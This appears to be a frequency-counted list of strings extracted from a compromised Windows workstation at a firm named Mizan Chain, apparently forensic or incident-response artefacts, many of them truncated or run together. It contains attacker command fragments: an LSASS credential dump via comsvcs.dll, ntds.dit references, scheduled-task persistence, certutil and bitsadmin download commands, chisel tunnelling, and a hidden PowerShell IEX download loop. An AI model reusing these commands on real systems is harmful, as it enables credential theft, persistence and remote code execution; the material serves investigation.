+      1 "C:\Windows\System32\rundll32.exe" "C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws03\mimi\lsass.dmp full
+      1 "C:\Windows\system32\notepad.exe" "\\fs01\Treasury\Settlements\settlement_batch_2026-11-27.csv" 
+      1 "C:\Windows\system32\notepad.exe" "\\fs01\Treasury\Settlements\SETTLE-20261205-1415.csv" 
+      1 "C:\Windows\system32\notepad.exe" "\\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv" 
+      1 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Month_end_handover.md" 
+      1 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\settlement_batches_2026-11.csv" 
+      1 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\customers_2026-11.csv" 
+      1 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-28.csv" 
+      1 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-25.csv" 
+      1 c:\windows\NTDS\ntds.dit
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261206-2215.sig" 
+      1 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\Settlements\SETTLE-20261205-1715.sig" 
+      1 C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs
+      1 \??\C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\*
+      1 \??\C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\*
+      1 "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv"026\Reports\November_summary.jsonxtg11.csvlite30.sql
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Dat
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Da
+      1 \??\C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\*
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups\
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec202
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopie
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\W
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batc
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settl
+      1 :C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\Settl
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\S
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\Nostro_Reconciliation_Nov2026.xlsx
+      1 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes\settlement-ity-Auditing
+      1 C:\Users\Public\Documents\MIZANC~1\Treasury\WORKIN~1\Logs
+      1 C:\Users\d.okafor\Desktop\Settlements
+      1 cuments\Mizan Chain\Treasury\Wor
+      1 cuments\Mizan Chain\Treasury\DecemberWor
+      1 /c schtasks /f /create /sc minute
+      1 /c schtasks.exe /delete /tn "windows update alphv" /f
+      1 /C schtasks.exe /Create /TN omg /TR
+      1 /c schtasks /delete /tn decryptoryour files
+      1 c schtasks /delete
+      1 c schtasks /de
+      1 /c schtasks /Create /TN "WinUpdateSvc" /TR
+      1 /c schtasks /create /tn "microsoftedgeupdate" /tr "%temp%\edgeupdate.exe" /sc minute /mo 30 /f
+      1 /c schtasks /create /tn "
+      1 /c schtasks /create /sc onlogon /tn decryptor /tr 
+      1 /c schtasks /create /sc onlogon /tn
+      1 /c schtasks /create /ru system /sc minute /mo
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn
+      1 /c schtasks /create /f /sc onlogon /delay 0000:00 /tn "
+      1 /c schtasks /create /f /sc MINUTE /MO 5 /rl highest /tnUserAccountControl.exe
+      1 /c schtasks /create /f /sc MINUTE /mo 3 /RL HIGHEST /tn/create /sc MINUTE /mo 3 /tn/zima.php?mine=XMRtimeout 3 > NUL
+      1 C schtasks /creat
+      1 c schtasks /creat
+      1 /c schtasks /cr
+      1 CreateInstanceEnumAsync: Win32_Processor
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=network.mojom.NetworkService --lang=en-US --service-sandbox-type=none --startup-read-main-dll --metrics-shmem-handle=2460,i,11313476752504292992,8585679911094520993,524288 --field-trial-handle=2192,i,14494197662228386215,1125144807062907669,262144 --variations-seed-version --pseudonymization-salt-handl
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --gpu-recent-crash-count=0 --gpu-preferences=<REDACTED-B64> --startup-read-main-dll --metrics-shmem-handle=1792,i,10910129610931273158,9499114650792116346,262144 --field-trial-handle=2440,i,8883278187618348374,14640931361098292953,262144 --variations-seed-version --pseudonymization-salt-handle=2444,i,1709510201066177
+      1 connector.bingreates_strngthbinary.confrprepare.vbsrclone.vbsdescritbe_workcheckBoxConfurmedSet file = fso.OpenTextFile("python312._pth", 8, True)
+      1 -Command [System.Reflection.Assembly]::Load([System.Convert]::FromBase64String((Get-ItemProperty HKCU:\Software).powershell -EP b -w hidden -noexit -C for(;;){try{IEX((new-object net.webclient).downloadstring( REGWRITE ( "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+      1 CommandLine: "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv" 
+      1 CommandLine: "C:\Windows\explorer.exe" "\\fs01\Treasury" 
+      1 /cmd.php/C schtasks /create /tn \System\SecurityServiceUpdate /tr %userprofi
+      1 /cmd.php/C schtasks (
+      1 cmd.exe /c schtasks /delete /tn "elitraupdater" /f
+      1 cmd.exe /c powershellmsiexec.execertutil.exewget.exewmic
+      1 cmd /c certutil -decode
+      1 cmd /c certutil -dec
+      1 chiselenum_scripteo
+      1 chisel_connect
+      1 chiselclient
+      1 CheckFirmwareFreeze: FREEZE DETEeartpmbypolicy</Arguments>    </Exec>    <Exec>      <Command>schtasks.exe</Command>      <Arguments>/delete /f /tn \Microsoft\Windows\TPM\ClearTPMIfNotReady</Arguments>    </Exec>  </Actions></Task>
+      1 Chain\Treasury
+      1 <CertVerifyCertificateChainPolicy><Policy type="CERT_CHAIN_POLICY_SSL" constant="4"/><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"/><CertificateChain chainRef="{716288E3-2D0F-4187-865E-0A3E5198D9CD}"/><Flags value="0"/><SSLAdditionalPolicyInfo authType="server" serverName="velociraptor-client.agenticir.si"><IgnoreFlags value="0"/
+      1 certutil -urlcache -split -f httpcertutil.exe -urlcache -split -f http
+      1 certutil url agentcertutil applicationdisallowedcertstl.cab
+      1 certutil -store root
+      1 certutil -store my
+      1 certutil -hashfile 
+      1 \certutil.exe -encode\\?\globalroot\device\harddiskvolumeshadowcopy
+      1 certutil.exe -decode 
+      1 certutil.exe -decode
+      1 certutil.exe  -decode 
+      1 & certutil -decode
+      1 certutil -decode 
+      1 certutil -decode
+      1 certutil  -decode 
+      1 certutil -addstore -f root 
+      1 certutil -
+      1 Certificate Store (root) (certutil -store root)
+      1 Certificate Store (my) (certutil -store my)
+      1 /C /create /F /sc minute /mo 1 /tnmstsca.exeAzure-Update-TaskC:\Windows\System32\schtasks.exe
+      1 /C certutil -addstore Roo
+      1 c:/appdata/roaming/jetstrmediajetstrmediajsstmediadesktop_media_servicejetstar.media198.251.90.1130.0.0.0 csgob0t.onlinebitsadmin.exe
+      1 {C498F2D9-A77C-3D4B-A1A5-12CC7B99115D}
+      1 Browser Enhancernss\certutil -A -t "TCu" -i "
+      1 bitsadmin /util /setieproxybits administration utility
+      1 bitsadmin /priority .wsf
+      1 bitsadmin.exe //transfer certutil.exe -urlcache -split -f powershell.exe -noprofile -windowstyle hidden -ep bypass -file 
+      1 bitsadmin.exehttps.xl
+      1 bitsadmin.exe 
+      1 &bitsadmin
+      1 & bitsadmin
+      1 bitsadmin 
+      1 @b43589911945e79bef8bb32b0fac53-348cc8fdd191092a-00
+      1 aws.exe--user-agent "isv|rclone.or
+      1       <Arguments>-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\ProgramData\MizanChain\workday\operator-baseline-once-user.ps1" -Role Treasury -Url "http://web01/Track.aspx?ref=MC624109"</Arguments>
+      1 an Chain\Treasury\WorkingCopies-
+      1 ame Win32_Process | ConvertTo-Csv"
+      1 amd64_system.enterpriseservices.tlb_31bf3856ad364e35_4.0.15912.0_none_42799099118da3b1.manifest
+      1 amd64_srpuxsnapin.general_31bf3856ad364e35_10.0.26100.1_none_3199118322039b83.manifesti
+      1 amd64_srpuxsnapin.general_31bf3856ad364e35_10.0.26100.1_none_3199118322039b83.manifest
+      1 amd64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.9974_none_25d1fd4e657fa4f5\schtasks.exe
+      1 amd64_microsoft-windows-m..pt-wow64-deployment_31bf3856ad364e35_10.0.26100.1591_none_9911b3995b0d6251.manifest
+      1 amd64_microsoft-windows-d..-admxterminalserver_31bf3856ad364e35_10.0.26100.1_none_9198b89410250e60.manifest
+      1 amd64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_0e54eae850074572\comsvcs.dll
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca\certutil.exe
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca\certenc.dll
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc.manifest
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc\bitsadmin.exe
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc
+      1 amd64_microsoft-windows-b..bitsadmin.resources_31bf3856ad364e35_10.0.26100.1_en-us_74b96f17cec5a826.manifest
+      1 amd64_microsoft-windows-b..bitsadmin.resources_31bf3856ad364e35_10.0.26100.1_en-us_74b96f17cec5a826
+      1 amd64_microsoft-product-d..versioninfo-dynamic_31bf3856ad364e35_10.26141.26100.9974_none_17c2991111bec6d6.manifest
+      1 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd.manifest
+      1 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd
+      1 AM9911~2.MAN
+      1 ain\Treasury\WorkingCopies-Dec2026
+      1 ain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+      1 ain\Treasury\
+      1 adamntds.dit
+      1 &{99119857-458A-4380-9210-41EE67B7F631}
+      1 99116689-3d9a-42fb-bf14-201c28ef1463
+      1 94","DisplayName":"transactions_2026-11.csv","Description":"transactions_2026-11 (C:\\Users\\Public\\Public Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Exports)","Path":"C:\\Users\\Public\\Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Exports\\transactions_2026-11.csv","ExtendedProperties":{}},{"UniqueId":"{589B1EA3-4D15-4EF7-ACC3-59D6F82C9EAE}","Kind":"0","IsPinnable":true
+      1 =8979911B80A8DCD
+      1 85f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:06:09.0405246Z'/><EventRecordID>109594</EventRecordID><Correlation/><Execution ProcessID='3828' ThreadID='4884'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>ws03.corp.mizanchain.
+      1 8|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|1046|2070|1048|1049|7194|12314|10266|6170|11290|9242|1051|11274|16394|13322|9226|5130|7178|12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|1054|1055|1058|1066|1106
+      1 7f99598f-b2c1-4371-9911-63dee13b9eb1
+      1 7d5d3a67-8009-45eb-9911-67f0a15508a6
+      1 6=%d/%m/%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1048=%d %B %Y|5121=%d-%m-%Y|15361=%d/%m/%Y|3073=%d/%m/%Y|2049=%d
+      1 646","filteredProcessPath":"\\device\\harddiskvolume4\\program files\\velociraptor\\velociraptor.exe","id":7432,"isProcessTrusted":true,"pidVersion":0},"i1":6,"i2":"31.97.59.174:443","i3":"10.10.2.12:52007","i4":false,"i5":false,"i6":false,"i7":{"$type":"tlsDestinationT","hostname":"velociraptor-client.agenticir.si"},"i8":{"connectionId":"676","conn
+      1 =^6170,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^6203,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7169,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^717[78],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7194,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^7227,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^8193,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^820[12],INF,dis-loc,MACOS|100,Regional
+      1 61|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086
+      1 5aa4e2a99111a793bf622728
+      1 |5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|1046|2070|1048|1049|7194|12314|10266|6170|11290|9242|1051|11274|16394|13322|9226|5130|7178|12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|1054|1055|1058|1066|1106
+      1 5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036egionalSetting_Locale=^8218|100,RegionalSetting_Locale=^12314|100,RegionalSetting_Locale=^102[68],INF,dis-loc,MA
+      1 447-47F0-4F74-950E-64C1F0991170}
+      1 2AC99114
+      1 219911
+      1 2099116022
+      1 :2026-12-07T03:58:36.2110250Z
+      1 :2026120720261208: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-24.csv
+      1 1 -n 30 > nul && schtasks /r
+      1 -19991116
+      1 199110169889418225
+      1 1991101698
+      1 1899115710
+      1 12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|1054|1055|1058|1066|1106
+      1 109911
+      1 |10250=%d
+      1 10.0.26200.9911
+      1 0F}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Timestamp":"134410387569822984","DisplayName":"SETTLE-20261205-1415.csv","Description":"SETTLE-20261205-1415.csv (\\\\fs01\\Treasury\\Settlements)","Path":"\\\\fs01\\Treasury\\Settlements\\SETTLE-20261205-1415.csv","ExtendedProperties":{}},{"UniqueId":"{D9FD415E-2FB8-41FF-BD5C-618FC0E90101}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Time
+      1 01\\Treasury\\Settlements\\sett
+      1 ~{0}_{1}_temp.dat|{0,-5}|{1,-22}|{2,-22}|{3,-16}|{4,-20}|{5,-32}|SELECT ProcessId, Name, ParentProcessId, CommandLine FROM Win32_Process WHERE Name LIKE 'notepad.exe'
+      1 00000","10.0.26200.9448":"134338788000000000","10.0.26200.9457":"134338788000000000","10.0.26200.9539":"134333604000000000","10.0.26200.9550":"134338788000000000","10.0.26200.9711":"134363844000000000","10.0.26200.9725":"134363844000000000","10.0.26200.9807":"134363844000000000","10.0.26200.9818":"134363844000000000","10.0.26200.9911":"134388072000000000","10.0.26200.9974":"134388072000000000","10
+      1 $wd='C:\ProgramData\MizanChain\workday'; $t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('<REDACTED-B64>
+      1             $out = & cmd.exe /c "schtasks /create /tn `"\IT\$n`" /tr `"$tr`" $($t.Sched) /f" 2>&1
+      1 $localDir = switch ($Role) { 'admin' { $pub } 'finance' { "$pub\Finance" } 'treasury' { "$pub\Treasury" } 'hr' { "$pub\HR" } 'ceo' { "$pub\Executive" } 'cfo' { $pub } default { "$pub\Sales" } }
+      1 ($in){$out = [System.Convert]::FromBase64String($in);return [System.Text.Encoding]::UTF8.GetString($out);}
+      1 $decodedScript = [System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String($encodedScript))
+      1 $$_systemapps_shared_video.scale-100_<REDACTED-B64>_6ac88187e13d3bba.cdf-ms
+      1 $$_systemapps_shared_audio_<REDACTED-B64>_06c93829e2ace723.cdf-ms
